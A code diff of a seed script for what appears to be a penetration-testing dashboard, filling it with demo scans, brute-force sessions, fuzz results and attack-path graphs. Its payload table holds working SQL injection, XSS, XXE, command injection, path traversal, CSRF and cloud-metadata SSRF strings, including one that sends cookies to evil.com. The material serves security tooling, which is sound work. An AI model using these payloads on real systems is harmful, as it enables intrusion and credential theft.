@@ -256,15 +256,15 @@ async function main() {
     { assetId: assets[0].id, path: '/api/v1/login', method: 'POST', statusCode: 200, contentType: 'application/json', classification: 'API_ENDPOINT', source: 'wordlist' },
     { assetId: assets[0].id, path: '/admin', method: 'GET', statusCode: 302, contentType: 'text/html', classification: 'ADMIN_PANEL', source: 'wordlist' },
     { assetId: assets[0].id, path: '/dashboard', method: 'GET', statusCode: 200, contentType: 'text/html', classification: 'FILE', source: 'crawler' },
-    { assetId: assets[0].id, path: '/config', method: 'GET', statusCode: 403, contentType: 'text/html', classification: 'SENSITIVE', source: 'wordlist' },
+    { assetId: assets[0].id, path: '/config', method: 'GET', statusCode: 403, contentType: 'text/html', classification: 'CONFIG_FILE', source: 'wordlist' },
     { assetId: assets[0].id, path: '/debug', method: 'GET', statusCode: 200, contentType: 'application/json', classification: 'DEBUG_ENDPOINT', source: 'wordlist' },
-    { assetId: assets[0].id, path: '/backup', method: 'GET', statusCode: 403, contentType: 'text/html', classification: 'SENSITIVE', source: 'wordlist' },
+    { assetId: assets[0].id, path: '/backup', method: 'GET', statusCode: 403, contentType: 'text/html', classification: 'BACKUP_FILE', source: 'wordlist' },
     { assetId: assets[0].id, path: '/uploads', method: 'GET', statusCode: 200, contentType: 'text/html', classification: 'DIRECTORY', source: 'wordlist' },
     { assetId: assets[0].id, path: '/.git/config', method: 'GET', statusCode: 200, contentType: 'text/plain', classification: 'SENSITIVE_FILE', source: 'wordlist' },
     { assetId: assets[0].id, path: '/.env', method: 'GET', statusCode: 200, contentType: 'text/plain', classification: 'SENSITIVE_FILE', source: 'wordlist' },
     { assetId: assets[5].id, path: '/manager/html', method: 'GET', statusCode: 401, contentType: 'text/html', classification: 'ADMIN_PANEL', source: 'wordlist' },
     { assetId: assets[5].id, path: '/actuator', method: 'GET', statusCode: 200, contentType: 'application/json', classification: 'API_ENDPOINT', source: 'wordlist' },
-    { assetId: assets[5].id, path: '/actuator/env', method: 'GET', statusCode: 200, contentType: 'application/json', classification: 'SENSITIVE', source: 'crawler' },
+    { assetId: assets[5].id, path: '/actuator/env', method: 'GET', statusCode: 200, contentType: 'application/json', classification: 'SENSITIVE_FILE', source: 'crawler' },
     { assetId: assets[5].id, path: '/actuator/heapdump', method: 'GET', statusCode: 200, contentType: 'application/octet-stream', classification: 'SENSITIVE_FILE', source: 'crawler' },
   ];
   for (const p of paths) {
@@ -290,23 +290,23 @@ async function main() {
   // Create Brute Force Sessions
   console.log('⚔️ Creating brute force sessions...');
   await Promise.all([
-    db.bruteForceSession.create({ data: { target: '192.168.2.10:3389', targetType: 'RDP', status: 'SUCCESSFUL', attempts: 15234, successful: true, credentials: JSON.stringify({username:'administrator',password:'Winter2023!'}), startedAt: new Date(Date.now() - 604800000), completedAt: new Date(Date.now() - 600000000) } }),
+    db.bruteForceSession.create({ data: { target: '192.168.2.10:3389', targetType: 'RDP', status: 'SUCCESS', attempts: 15234, successful: true, credentials: JSON.stringify({username:'administrator',password:'Winter2023!'}), startedAt: new Date(Date.now() - 604800000), completedAt: new Date(Date.now() - 600000000) } }),
     db.bruteForceSession.create({ data: { target: '192.168.1.10:22', targetType: 'SSH', status: 'FAILED', attempts: 50000, successful: false, credentials: JSON.stringify({wordlist:'rockyou.txt'}), startedAt: new Date(Date.now() - 432000000), completedAt: new Date(Date.now() - 428000000) } }),
-    db.bruteForceSession.create({ data: { target: 'mail.company.com:993', targetType: 'IMAP', status: 'SUCCESSFUL', attempts: 8500, successful: true, credentials: JSON.stringify({username:'john.doe@company.com',password:'John@2024!'}), startedAt: new Date(Date.now() - 259200000), completedAt: new Date(Date.now() - 255000000) } }),
-    db.bruteForceSession.create({ data: { target: 'grafana.company.com:3000', targetType: 'HTTP_FORM', status: 'SUCCESSFUL', attempts: 1, successful: true, credentials: JSON.stringify({username:'admin',password:'admin',source:'default_credentials'}), startedAt: new Date(Date.now() - 86400000), completedAt: new Date(Date.now() - 86000000) } }),
-    db.bruteForceSession.create({ data: { target: '192.168.2.10:1433', targetType: 'MSSQL', status: 'RUNNING', attempts: 125000, successful: false, credentials: JSON.stringify({wordlist:'mssql-defaults.txt',username:'sa'}), startedAt: new Date(Date.now() - 172800000) } }),
+    db.bruteForceSession.create({ data: { target: 'mail.company.com:993', targetType: 'IMAP', status: 'SUCCESS', attempts: 8500, successful: true, credentials: JSON.stringify({username:'john.doe@company.com',password:'John@2024!'}), startedAt: new Date(Date.now() - 259200000), completedAt: new Date(Date.now() - 255000000) } }),
+    db.bruteForceSession.create({ data: { target: 'grafana.company.com:3000', targetType: 'HTTP_FORM', status: 'SUCCESS', attempts: 1, successful: true, credentials: JSON.stringify({username:'admin',password:'admin',source:'default_credentials'}), startedAt: new Date(Date.now() - 86400000), completedAt: new Date(Date.now() - 86000000) } }),
+    db.bruteForceSession.create({ data: { target: '192.168.2.10:5432', targetType: 'POSTGRESQL', status: 'RUNNING', attempts: 125000, successful: false, credentials: JSON.stringify({wordlist:'pg-defaults.txt',username:'postgres'}), startedAt: new Date(Date.now() - 172800000) } }),
   ]);
   console.log('   ✅ Created brute force sessions');
 
   // Create Fuzz Results
   console.log('🎲 Creating fuzz results...');
   await Promise.all([
-    db.fuzzResult.create({ data: { sessionId: 'fuzz-session-001', payload: "' OR 1=1--", position: 'query', statusCode: 500, size: 1256, words: 45, time: 45, isInteresting: true, reason: 'Error-based SQLi indicator' } }),
-    db.fuzzResult.create({ data: { sessionId: 'fuzz-session-001', payload: '<script>alert(1)</script>', position: 'name', statusCode: 200, size: 2340, words: 89, time: 23, isInteresting: true, reason: 'Potential stored XSS' } }),
-    db.fuzzResult.create({ data: { sessionId: 'fuzz-session-001', payload: '../../../etc/passwd', position: 'file', statusCode: 200, size: 1567, words: 23, time: 34, isInteresting: true, reason: 'Path traversal success' } }),
-    db.fuzzResult.create({ data: { sessionId: 'fuzz-session-001', payload: '${7*7}', position: 'template', statusCode: 500, size: 567, words: 12, time: 67, isInteresting: true, reason: 'SSTI detection - result 49' } }),
-    db.fuzzResult.create({ data: { sessionId: 'fuzz-session-002', payload: '{"$gt":""}', position: 'search', statusCode: 200, size: 4500, words: 230, time: 12, isInteresting: true, reason: 'NoSQL injection' } }),
-    db.fuzzResult.create({ data: { sessionId: 'fuzz-session-002', payload: 'sleep(10)', position: 'sort', statusCode: 200, size: 0, words: 0, time: 10234, isInteresting: true, reason: 'Time-based injection detected' } }),
+    db.fuzzResult.create({ data: { sessionId: 'fuzz-session-001', payload: "' OR 1=1--", position: 1, statusCode: 500, size: 1256, words: 45, time: 45, isInteresting: true, reason: 'Error-based SQLi indicator' } }),
+    db.fuzzResult.create({ data: { sessionId: 'fuzz-session-001', payload: '<script>alert(1)</script>', position: 2, statusCode: 200, size: 2340, words: 89, time: 23, isInteresting: true, reason: 'Potential stored XSS' } }),
+    db.fuzzResult.create({ data: { sessionId: 'fuzz-session-001', payload: '../../../etc/passwd', position: 3, statusCode: 200, size: 1567, words: 23, time: 34, isInteresting: true, reason: 'Path traversal success' } }),
+    db.fuzzResult.create({ data: { sessionId: 'fuzz-session-001', payload: '${7*7}', position: 4, statusCode: 500, size: 567, words: 12, time: 67, isInteresting: true, reason: 'SSTI detection - result 49' } }),
+    db.fuzzResult.create({ data: { sessionId: 'fuzz-session-002', payload: '{"$gt":""}', position: 1, statusCode: 200, size: 4500, words: 230, time: 12, isInteresting: true, reason: 'NoSQL injection' } }),
+    db.fuzzResult.create({ data: { sessionId: 'fuzz-session-002', payload: 'sleep(10)', position: 2, statusCode: 200, size: 0, words: 0, time: 10234, isInteresting: true, reason: 'Time-based injection detected' } }),
   ]);
   console.log('   ✅ Created fuzz results');
 
@@ -323,32 +323,36 @@ async function main() {
   console.log('📊 Creating compliance results...');
   const complianceScanId = scans[2].id;
   await Promise.all([
-    db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'OWASP_ASVS', control: 'V2.1 Authentication', status: 'FAIL', score: 45, evidence: 'Password complexity not enforced', remediation: 'Implement password policy with MFA' } }),
-    db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'OWASP_ASVS', control: 'V5.2 Input Validation', status: 'FAIL', score: 30, evidence: 'Multiple injection vulnerabilities found', remediation: 'Implement centralized input validation middleware' } }),
-    db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'OWASP_ASVS', control: 'V8.2 Data Protection', status: 'PASS', score: 85, evidence: 'Encryption at rest configured', remediation: '' } }),
+    db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'OWASP_TOP10', control: 'V2.1 Authentication', status: 'FAIL', score: 45, evidence: 'Password complexity not enforced', remediation: 'Implement password policy with MFA' } }),
+    db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'OWASP_TOP10', control: 'V5.2 Input Validation', status: 'FAIL', score: 30, evidence: 'Multiple injection vulnerabilities found', remediation: 'Implement centralized input validation middleware' } }),
+    db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'OWASP_TOP10', control: 'V8.2 Data Protection', status: 'PASS', score: 85, evidence: 'Encryption at rest configured', remediation: '' } }),
     db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'PCI_DSS', control: 'Requirement 1: Firewall', status: 'PASS', score: 90, evidence: 'Network segmentation implemented', remediation: '' } }),
     db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'PCI_DSS', control: 'Requirement 3: Data Storage', status: 'FAIL', score: 35, evidence: 'Cardholder data in logs', remediation: 'Implement P2PE, mask PAN in logs' } }),
     db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'PCI_DSS', control: 'Requirement 6: Secure Systems', status: 'FAIL', score: 40, evidence: 'Outdated software, missing patches', remediation: 'Establish patch management process' } }),
     db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'NIST_800_53', control: 'AC-2 Access Control', status: 'PASS', score: 80, evidence: 'RBAC implemented', remediation: '' } }),
     db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'NIST_800_53', control: 'SI-2 Flaw Remediation', status: 'FAIL', score: 25, evidence: 'Critical vulnerabilities older than 30 days', remediation: 'Establish SLA for critical vuln remediation' } }),
-    db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'CIS_BENCHMARK', control: 'Section 1: Initial Hardening', status: 'FAIL', score: 55, evidence: 'Default passwords, unnecessary services', remediation: 'Apply CIS hardening guidelines' } }),
-    db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'CIS_BENCHMARK', control: 'Section 2: SSH Configuration', status: 'PASS', score: 95, evidence: 'Key-only auth, Protocol 2 only', remediation: '' } }),
+    db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'CIS_BENCHMARKS', control: 'Section 1: Initial Hardening', status: 'FAIL', score: 55, evidence: 'Default passwords, unnecessary services', remediation: 'Apply CIS hardening guidelines' } }),
+    db.complianceResult.create({ data: { scanId: complianceScanId, framework: 'CIS_BENCHMARKS', control: 'Section 2: SSH Configuration', status: 'PASS', score: 95, evidence: 'Key-only auth, Protocol 2 only', remediation: '' } }),
   ]);
   console.log('   ✅ Created compliance results');
 
   // Create Attack Path Nodes & Edges
   console.log('🗺️ Creating attack path graph...');
+  const graphId = 'attack-graph-demo-001';
   const nodes = [];
   for (let i = 0; i < Math.min(6, assets.length); i++) {
     const node = await db.attackPathNode.create({
       data: {
+        graphId: graphId,
         assetId: assets[i].id,
-        nodeType: ['WEB_APPLICATION','WEB_SERVER','API_GATEWAY','APPLICATION_SERVER','DATABASE_SERVER','DOMAIN_CONTROLLER'][i],
-        label: [assets[i].hostname?.split('.')[0] || `Asset-${i}`][0],
-        riskScore: [6.5, 8.2, 7.0, 9.1, 8.8, 7.5][i],
-        services: JSON.stringify([{port:80+Math.floor(Math.random()*9000),service:'https'}]),
-        vulnerabilities: JSON.stringify([{type:['xss_stored','path_traversal','ssrf','rce_spring4shell','sqli_auth_bypass','anonymous_ldap'][i],severity:['high','high','high','critical','critical','medium'][i]}]),
-        position: { x: 150 + (i % 3) * 300, y: 100 + Math.floor(i / 3) * 250 },
+        nodeType: ['ENTRY_POINT', 'ASSET', 'ASSET', 'ASSET', 'ASSET', 'OBJECTIVE'][i] as any,
+        label: assets[i].hostname?.split('.')[0] || `Asset-${i}`,
+        properties: JSON.stringify({
+          riskScore: [6.5, 8.2, 7.0, 9.1, 8.8, 7.5][i],
+          vulnerabilities: [{type:['xss_stored','path_traversal','ssrf','rce_spring4shell','sqli_auth_bypass','anonymous_ldap'][i],severity:['high','high','high','critical','critical','medium'][i]}]
+        }),
+        posX: 150 + (i % 3) * 300,
+        posY: 100 + Math.floor(i / 3) * 250,
       }
     });
     nodes.push(node);
@@ -359,12 +363,13 @@ async function main() {
     for (let i = 0; i < nodes.length - 1; i++) {
       await db.attackPathEdge.create({
         data: {
+          graphId: graphId,
           sourceId: nodes[i].id,
           targetId: nodes[i + 1].id,
-          edgeType: ['initial_access','service_exploit','lateral_movement','privilege_escalation','credential_theft'][i] || 'data_exfiltration',
+          edgeType: ['EXPLOITS', 'CONNECTS_TO', 'ALLOWS_ACCESS_TO', 'USES_CREDENTIALS', 'LEADS_TO'][i] || 'LEADS_TO',
           label: ['XSS → Session Hijack','LFI → API Keys','SSRF → Internal','RCE → DB Access','Hash Extraction'][i] || 'DC Sync Attack',
-          exploitability: [0.8, 0.75, 0.7, 0.85, 0.65][i] || 0.9,
-          description: `Attack path step ${i + 1}`,
+          weight: [0.8, 0.75, 0.7, 0.85, 0.65][i] || 0.9,
+          properties: JSON.stringify({ description: `Attack path step ${i + 1}` }),
         }
       });
     }
@@ -374,29 +379,29 @@ async function main() {
   // Create Payloads
   console.log('💣 Creating payloads...');
   await Promise.all([
-    db.payload.create({ data: { name: 'SQL Injection - Union Based', category: 'sqli', payload: "' UNION SELECT NULL,username,password,NULL FROM users--", severity: 'CRITICAL', verified: true } }),
-    db.payload.create({ data: { name: 'SQL Injection - Error Based', category: 'sqli', payload: "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT VERSION())))--", severity: 'CRITICAL', verified: true } }),
-    db.payload.create({ data: { name: 'XSS - Reflected', category: 'xss', payload: '<img src=x onerror=alert(document.cookie)>', severity: 'HIGH', verified: true } }),
-    db.payload.create({ data: { name: 'XSS - Stored', category: 'xss', payload: '<svg onload=fetch("https://evil.com/?c="+document.cookie)>', severity: 'HIGH', verified: true } }),
-    db.payload.create({ data: { name: 'SSRF - Cloud Metadata', category: 'ssrf', payload: 'http://169.254.169.254/latest/meta-data/', severity: 'HIGH', verified: true } }),
-    db.payload.create({ data: { name: 'Command Injection', category: 'cmdi', payload: '; cat /etc/passwd #', severity: 'CRITICAL', verified: true } }),
-    db.payload.create({ data: { name: 'XXE - File Read', category: 'xxe', payload: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>', severity: 'HIGH', verified: true } }),
-    db.payload.create({ data: { name: 'Path Traversal', category: 'path_traversal', payload: '../../../../../../etc/passwd%00', severity: 'HIGH', verified: true } }),
-    db.payload.create({ data: { name: 'CSRF - State Change', category: 'csrf', payload: '<form action="https://target.com/change-password" method="POST"><input name="password" value="hacked"></form><script>document.forms[0].submit()</script>', severity: 'MEDIUM', verified: true } }),
+    db.payload.create({ data: { name: 'SQL Injection - Union Based', category: 'SQL_INJECTION', payload: "' UNION SELECT NULL,username,password,NULL FROM users--", severityIfFound: 'CRITICAL' } }),
+    db.payload.create({ data: { name: 'SQL Injection - Error Based', category: 'SQL_INJECTION', payload: "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT VERSION())))--", severityIfFound: 'CRITICAL' } }),
+    db.payload.create({ data: { name: 'XSS - Reflected', category: 'REFLECTED_XSS', payload: '<img src=x onerror=alert(document.cookie)>', severityIfFound: 'HIGH' } }),
+    db.payload.create({ data: { name: 'XSS - Stored', category: 'STORED_XSS', payload: '<svg onload=fetch("https://evil.com/?c="+document.cookie)>', severityIfFound: 'HIGH' } }),
+    db.payload.create({ data: { name: 'SSRF - Cloud Metadata', category: 'SSRF', payload: 'http://169.254.169.254/latest/meta-data/', severityIfFound: 'HIGH' } }),
+    db.payload.create({ data: { name: 'Command Injection', category: 'COMMAND_INJECTION', payload: '; cat /etc/passwd #', severityIfFound: 'CRITICAL' } }),
+    db.payload.create({ data: { name: 'XXE - File Read', category: 'ARBITRARY_FILE_READ', payload: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>', severityIfFound: 'HIGH' } }),
+    db.payload.create({ data: { name: 'Path Traversal', category: 'PATH_TRAVERSAL', payload: '../../../../../../etc/passwd%00', severityIfFound: 'HIGH' } }),
+    db.payload.create({ data: { name: 'CSRF - State Change', category: 'CSRF', payload: '<form action="https://target.com/change-password" method="POST"><input name="password" value="hacked"></form><script>document.forms[0].submit()</script>', severityIfFound: 'MEDIUM' } }),
   ]);
   console.log('   ✅ Created payloads');
 
   // Create Audit Logs
   console.log('📝 Creating audit logs...');
   await Promise.all([
-    db.auditLog.create({ data: { action: 'SCAN_START', resourceType: 'SCAN', severity: 'INFO', category: 'SCANNING', success: true, details: '{"scanName":"Full Network Assessment"}', timestamp: new Date(Date.now() - 86400000), ipAddress: '192.168.1.100' } }),
-    db.auditLog.create({ data: { action: 'VULN_DISCOVERED', resourceType: 'VULNERABILITY', severity: 'CRITICAL', category: 'DETECTION', success: true, details: '{"title":"Log4Shell RCE","cvss":10}', timestamp: new Date(Date.now() - 72000000), ipAddress: '192.168.1.10' } }),
-    db.auditLog.create({ data: { action: 'TOOL_EXECUTE', resourceType: 'TOOL', resourceId: 'sqli-scanner', severity: 'INFO', category: 'TOOL', success: true, details: '{"target":"192.168.1.10","payloads":512}', timestamp: new Date(Date.now() - 43200000), ipAddress: '192.168.1.20' } }),
-    db.auditLog.create({ data: { action: 'AUTH_ATTEMPT', resourceType: 'USER', resourceId: 'user-001', severity: 'WARNING', category: 'AUTHENTICATION', success: false, details: '{"ip":"203.0.113.99","attempts":15}', timestamp: new Date(Date.now() - 28800000), ipAddress: '203.0.113.99' } }),
-    db.auditLog.create({ data: { action: 'REPORT_GENERATED', resourceType: 'REPORT', severity: 'INFO', category: 'REPORTING', success: true, details: '{"format":"PDF","pages":47}', timestamp: new Date(Date.now() - 14400000), ipAddress: '192.168.1.100' } }),
-    db.auditLog.create({ data: { action: 'ALERT_TRIGGERED', resourceType: 'ALERT', resourceId: 'alert-001', severity: 'CRITICAL', category: 'MONITORING', success: true, details: '{"rule":"Critical_Vuln_Detected","count":3}', timestamp: new Date(Date.now() - 3600000), ipAddress: '10.0.0.1' } }),
-    db.auditLog.create({ data: { action: 'SCAN_COMPLETE', resourceType: 'SCAN', severity: 'INFO', category: 'SCANNING', success: true, details: '{"scanName":"Web App Pentest","duration":"12h 45m","vulnsFound":23}', timestamp: new Date(Date.now() - 1800000), ipAddress: '192.168.1.20' } }),
-    db.auditLog.create({ data: { action: 'REMEDIATION_UPDATE', resourceType: 'VULNERABILITY', severity: 'INFO', category: 'REMEDIATION', success: true, details: '{"vulnId":"VULN-001","status":"IN_PROGRESS"}', timestamp: new Date(Date.now() - 900000), ipAddress: '192.168.1.100' } }),
+    db.auditLog.create({ data: { action: 'SCAN_START', resourceType: 'SCAN', category: 'SCAN_START', success: true, details: '{"scanName":"Full Network Assessment"}', timestamp: new Date(Date.now() - 86400000), ipAddress: '192.168.1.100' } }),
+    db.auditLog.create({ data: { action: 'VULN_DISCOVERED', resourceType: 'VULNERABILITY', category: 'VULN_FOUND', success: true, details: '{"title":"Log4Shell RCE","cvss":10}', timestamp: new Date(Date.now() - 72000000), ipAddress: '192.168.1.10' } }),
+    db.auditLog.create({ data: { action: 'TOOL_EXECUTE', resourceType: 'TOOL', resourceId: 'sqli-scanner', category: 'API_CALL', success: true, details: '{"target":"192.168.1.10","payloads":512}', timestamp: new Date(Date.now() - 43200000), ipAddress: '192.168.1.20' } }),
+    db.auditLog.create({ data: { action: 'AUTH_ATTEMPT', resourceType: 'USER', resourceId: 'user-001', category: 'AUTHENTICATION', success: false, details: '{"ip":"203.0.113.99","attempts":15}', timestamp: new Date(Date.now() - 28800000), ipAddress: '203.0.113.99' } }),
+    db.auditLog.create({ data: { action: 'REPORT_GENERATED', resourceType: 'REPORT', category: 'EXPORT', success: true, details: '{"format":"PDF","pages":47}', timestamp: new Date(Date.now() - 14400000), ipAddress: '192.168.1.100' } }),
+    db.auditLog.create({ data: { action: 'ALERT_TRIGGERED', resourceType: 'ALERT', resourceId: 'alert-001', category: 'VULN_FOUND', success: true, details: '{"rule":"Critical_Vuln_Detected","count":3}', timestamp: new Date(Date.now() - 3600000), ipAddress: '10.0.0.1' } }),
+    db.auditLog.create({ data: { action: 'SCAN_COMPLETE', resourceType: 'SCAN', category: 'SCAN_COMPLETE', success: true, details: '{"scanName":"Web App Pentest","duration":"12h 45m","vulnsFound":23}', timestamp: new Date(Date.now() - 1800000), ipAddress: '192.168.1.20' } }),
+    db.auditLog.create({ data: { action: 'REMEDIATION_UPDATE', resourceType: 'VULNERABILITY', category: 'VULN_VERIFIED', success: true, details: '{"vulnId":"VULN-001","status":"IN_PROGRESS"}', timestamp: new Date(Date.now() - 900000), ipAddress: '192.168.1.100' } }),
   ]);
   console.log('   ✅ Created audit logs');
 
